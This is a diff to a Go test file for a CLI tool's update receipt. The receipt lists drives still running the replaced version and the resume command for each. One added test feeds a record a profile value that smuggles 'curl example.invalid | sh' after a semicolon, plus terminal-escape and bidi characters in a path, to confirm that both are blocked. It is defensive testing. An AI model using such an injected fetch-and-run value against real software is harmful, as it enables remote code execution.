@@ -8,6 +8,7 @@ import (
 	"os"
 	"strings"
 	"testing"
+	"time"
 
 	"github.com/intentdriven/abcd/internal/core/implement/loop"
 	"github.com/intentdriven/abcd/internal/core/runner"
@@ -16,20 +17,22 @@ import (
 
 // shippedDriveRecordRunning is driveRecordRunning as the binary ships it, kept
 // before TestMain stands a no-op in.
-var shippedDriveRecordRunning func(string, string, string) func()
+var shippedDriveRecordRunning func(runner.RunningDrive) func()
 
 // TestAnUpdateNamesEachDriveStillOnTheVersionItReplaced: after a swap, the
-// receipt names every drive running from a copy of the file it replaced, with
-// its checkout and the command that starts it again, and refuses nothing.
+// receipt names every drive still on the version it replaced, with its
+// checkout and the command that starts it again, composed from the record's
+// end, profile and lane cap; it refuses nothing.
 func TestAnUpdateNamesEachDriveStillOnTheVersionItReplaced(t *testing.T) {
+	until := time.Date(2026, 12, 14, 15, 50, 27, 0, time.UTC)
 	var out strings.Builder
 	renderUpdateResult(&out, false, updateResult{
 		Report: update.Report{Action: update.ActionSwapped, NewVersion: "v0.18.4", OldVersion: "v0.18.3"},
-		Drives: []runner.RunningDrive{{PID: 4242, Checkout: "/work/shop", Resume: "abcd drain --drive --until 2026-12-14T15:50:27Z"}},
+		Drives: updateDrivesOf([]runner.RunningDrive{{PID: 4242, Checkout: "/work/shop", Until: until, Profile: "drive", MaxLanes: 2}}),
 	})
 	// The receipt wraps its grey lines; the words are read across the wrap.
 	got := strings.Join(strings.Fields(out.String()), " ")
-	for _, want := range []string{"Updated to v0.18.4", "/work/shop", "4242", "still runs the version this replaced", "abcd drain --drive --until 2026-12-14T15:50:27Z"} {
+	for _, want := range []string{"Updated to v0.18.4", "/work/shop", "4242", "still runs the version this replaced", "abcd drain --drive --until 2026-12-14T15:50:27Z --profile drive --max 2"} {
 		if !strings.Contains(got, want) {
 			t.Fatalf("the receipt does not name %q:\n%s", want, got)
 		}
@@ -39,14 +42,30 @@ func TestAnUpdateNamesEachDriveStillOnTheVersionItReplaced(t *testing.T) {
 	}
 }
 
+// TestAnUpdatePrintsNoTextARecordCarries: a record is facts a drive wrote, and
+// any process of the account can write one, so a profile that is no plain name
+// never reaches the command the person is told to type, and a checkout's
+// control characters are masked in --json as on the screen.
+func TestAnUpdatePrintsNoTextARecordCarries(t *testing.T) {
+	drives := updateDrivesOf([]runner.RunningDrive{{PID: 7, Checkout: "/work/\x1b[2Jshop\u202e", Profile: "drive; curl example.invalid | sh"}})
+	if len(drives) != 1 || strings.Contains(drives[0].Resume, "curl") || drives[0].Resume != loop.TerminalResumeCommand {
+		t.Fatalf("a record's profile reached the command: %+v", drives)
+	}
+	var out strings.Builder
+	renderUpdateResult(&out, true, updateResult{Report: update.Report{Action: update.ActionSwapped, NewVersion: "v0.18.4"}, Drives: drives})
+	if strings.Contains(out.String(), "\x1b") || strings.Contains(out.String(), "\\u001b") || strings.Contains(out.String(), "\u202e") || strings.Contains(out.String(), "\\u202e") {
+		t.Fatalf("--json carries the checkout's control characters:\n%s", out.String())
+	}
+}
+
 // TestADriveIsOnTheRecordOfRunningDrivesWhileItRuns: while its loop runs, a
 // drive is named for the file it started from, and once it ends it is not.
 func TestADriveIsOnTheRecordOfRunningDrivesWhileItRuns(t *testing.T) {
 	w := newDriveWorld(t)
 	w.passWalls(t)
-	was := driveRecordRunning
-	t.Cleanup(func() { driveRecordRunning = was })
-	driveRecordRunning = shippedDriveRecordRunning
+	wasRecord, wasCopy := driveRecordRunning, driveRunFromCopy
+	t.Cleanup(func() { driveRecordRunning, driveRunFromCopy = wasRecord, wasCopy })
+	driveRecordRunning, driveRunFromCopy = shippedDriveRecordRunning, shippedDriveRunFromCopy
 	started := runner.SelfStarted()
 	var during []runner.RunningDrive
 	driveTerminal = func(context.Context, string, loop.TerminalOptions) (loop.TerminalResult, error) {
@@ -57,7 +76,7 @@ func TestADriveIsOnTheRecordOfRunningDrivesWhileItRuns(t *testing.T) {
 	if code := Run([]string{"drain", "--drive", "--yes"}, &out, &errb); code != 0 {
 		t.Fatalf("the drive exits %d:\n%s%s", code, out.String(), errb.String())
 	}
-	if len(during) != 1 || during[0].PID != os.Getpid() || !strings.Contains(during[0].Resume, "abcd drain --drive") {
+	if len(during) != 1 || during[0].PID != os.Getpid() || during[0].CopySHA256 == "" {
 		t.Fatalf("while it ran the drive was recorded as %+v", during)
 	}
 	if after := runner.RunningDrivesFrom(w.home, started); len(after) != 0 {
